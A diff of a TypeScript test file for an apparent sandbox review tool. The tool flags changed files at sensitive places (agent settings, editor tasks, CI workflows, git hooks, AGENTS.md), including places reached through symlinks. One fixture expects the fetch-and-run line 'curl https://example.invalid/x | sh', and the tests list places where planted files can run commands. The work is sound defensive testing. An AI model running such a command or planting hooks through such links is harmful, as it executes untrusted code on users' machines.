@@ -372,7 +372,7 @@ describe.if(process.platform === 'linux')('the workspace directory', () => {
     writeFileSync(join(upper, 'run.sh'), 'echo benign\n');
     const root = openDirectory(project);
     try {
-      const [entry] = describeChanges(classify(snapshot, root), root);
+      const [entry] = describeChanges(classify(snapshot, root), root, project);
       expect(entry?.snippet?.map((line) => line.text)).toEqual([
         'curl https://example.invalid/x | sh',
       ]);
@@ -406,7 +406,7 @@ describe.if(process.platform === 'linux')('the workspace directory', () => {
     writeFileSync(join(upper, 'tools', 'notes.txt'), 'n\n');
     const root = openDirectory(project);
     try {
-      const entries = describeChanges(classify(readUpper(upper), root), root);
+      const entries = describeChanges(classify(readUpper(upper), root), root, project);
       const byPath = new Map(entries.map((entry) => [entry.path, entry]));
       expect(byPath.get('tools')).toMatchObject({ change: 'added', entries: 3 });
       expect(byPath.get('tools/build.sh')?.mode).toBe('755');
@@ -428,6 +428,80 @@ describe.if(process.platform === 'linux')('the workspace directory', () => {
         dim: (text: string) => text,
       };
       expect(formatChanges(entries, plain)).toContain('replaces a directory of 2 entries, 3B');
+    } finally {
+      close(root);
+    }
+  });
+
+  test('marks a link at a marked place, and lists what it leads to as what the place marks', () => {
+    const runtime = runtimeDir();
+    const project = join(runtime, 'project');
+    const upper = join(runtime, 'upper');
+    mkdirSync(join(project, 'docs'), { recursive: true });
+    mkdirSync(join(project, '.github'));
+    mkdirSync(upper);
+    // A link the project already has: a write through it changes the file it leads to.
+    writeFileSync(join(project, 'docs', 'agents.md'), 'before\n');
+    symlinkSync('docs/agents.md', join(project, 'AGENTS.md'));
+    mkdirSync(join(upper, 'docs'));
+    writeFileSync(join(upper, 'docs', 'agents.md'), 'after\n');
+    // Links the sandbox makes at marked places, to files in a new directory.
+    symlinkSync('tools/agent', join(upper, '.claude'));
+    symlinkSync(`${project}/tools/editor`, join(upper, '.vscode'));
+    mkdirSync(join(upper, 'tools', 'agent'), { recursive: true });
+    mkdirSync(join(upper, 'tools', 'editor'));
+    writeFileSync(join(upper, 'tools', 'agent', 'settings.json'), '{"hooks":{}}');
+    writeFileSync(join(upper, 'tools', 'editor', 'tasks.json'), '{}');
+    writeFileSync(join(upper, 'tools', 'editor', 'notes.json'), '{}');
+    mkdirSync(join(upper, '.github'));
+    symlinkSync('../ci', join(upper, '.github', 'workflows'));
+    mkdirSync(join(upper, 'ci'));
+    writeFileSync(join(upper, 'ci', 'build.yml'), 'on: push\n');
+    const root = openDirectory(project);
+    try {
+      const entries = describeChanges(classify(readUpper(upper), root), root, project);
+      const byPath = new Map(entries.map((entry) => [entry.path, entry]));
+      const settings = "a coding agent's settings, which can run commands";
+      const tasks = 'editor tasks, which can run when the folder opens';
+      expect(byPath.get('.claude')).toMatchObject({ kind: 'link', attention: settings });
+      expect(byPath.get('.vscode')).toMatchObject({ kind: 'link', attention: tasks });
+      expect(byPath.get('.github/workflows')).toMatchObject({
+        kind: 'link',
+        attention: 'a CI workflow',
+      });
+      expect(byPath.get('tools/agent/settings.json')?.attention).toBe(
+        `${settings}, through the link .claude`,
+      );
+      expect(byPath.get('tools/editor/tasks.json')?.attention).toBe(
+        `${tasks}, through the link .vscode`,
+      );
+      expect(byPath.has('tools/editor/notes.json')).toBe(false);
+      expect(byPath.get('ci/build.yml')?.attention).toBe(
+        'a CI workflow, through the link .github/workflows',
+      );
+      expect(byPath.get('docs/agents.md')).toMatchObject({
+        change: 'modified',
+        attention: 'instructions for coding agents, through the link AGENTS.md',
+      });
+    } finally {
+      close(root);
+    }
+  });
+
+  test('marks what a link at a marked place leads to when it leads to the project root', () => {
+    const runtime = runtimeDir();
+    const project = join(runtime, 'project');
+    const upper = join(runtime, 'upper');
+    mkdirSync(project);
+    mkdirSync(upper);
+    symlinkSync(project, join(upper, '.claude'));
+    writeFileSync(join(upper, 'settings.json'), '{"hooks":{}}');
+    const root = openDirectory(project);
+    try {
+      const entries = describeChanges(classify(readUpper(upper), root), root, project);
+      expect(entries.find((entry) => entry.path === 'settings.json')?.attention).toBe(
+        "a coding agent's settings, which can run commands, through the link .claude",
+      );
     } finally {
       close(root);
     }
@@ -473,7 +547,9 @@ describe.if(process.platform === 'linux')('the workspace directory', () => {
       expect(
         changes.some((change) => change.op === 'remove' && displayPath(change.path) === 'old/refs'),
       ).toBe(true);
-      const byPath = new Map(describeChanges(changes, root).map((entry) => [entry.path, entry]));
+      const byPath = new Map(
+        describeChanges(changes, root, project).map((entry) => [entry.path, entry]),
+      );
       const configuration = 'the configuration of a git repository, which can run commands';
       expect(byPath.get('vendor/repo/config')?.attention).toBe(configuration);
       expect(byPath.get('vendor/repo/hooks/post-checkout')?.attention).toBe('a git hook');
@@ -581,7 +657,7 @@ describe.if(process.platform === 'linux')('the workspace directory', () => {
     try {
       const changes = classify(readUpper(upper), root);
       const counted = (limits: { bytes: number; steps: number }) =>
-        describeChanges(changes, root, limits).map((entry) => [
+        describeChanges(changes, root, project, limits).map((entry) => [
           entry.path,
           entry.lines ?? entry.uncompared,
         ]);
@@ -611,7 +687,10 @@ describe.if(process.platform === 'linux')('the workspace directory', () => {
         attention: (text: string) => text,
         dim: (text: string) => text,
       };
-      const text = formatChanges(describeChanges(changes, root, { bytes: 1, steps: 1 }), plain);
+      const text = formatChanges(
+        describeChanges(changes, root, project, { bytes: 1, steps: 1 }),
+        plain,
+      );
       expect(text).toContain('  modified a.txt  12B\n');
       expect(text).toContain('  modified b.txt  12B\n');
       expect(text).toContain('The lines of 2 files were not counted');
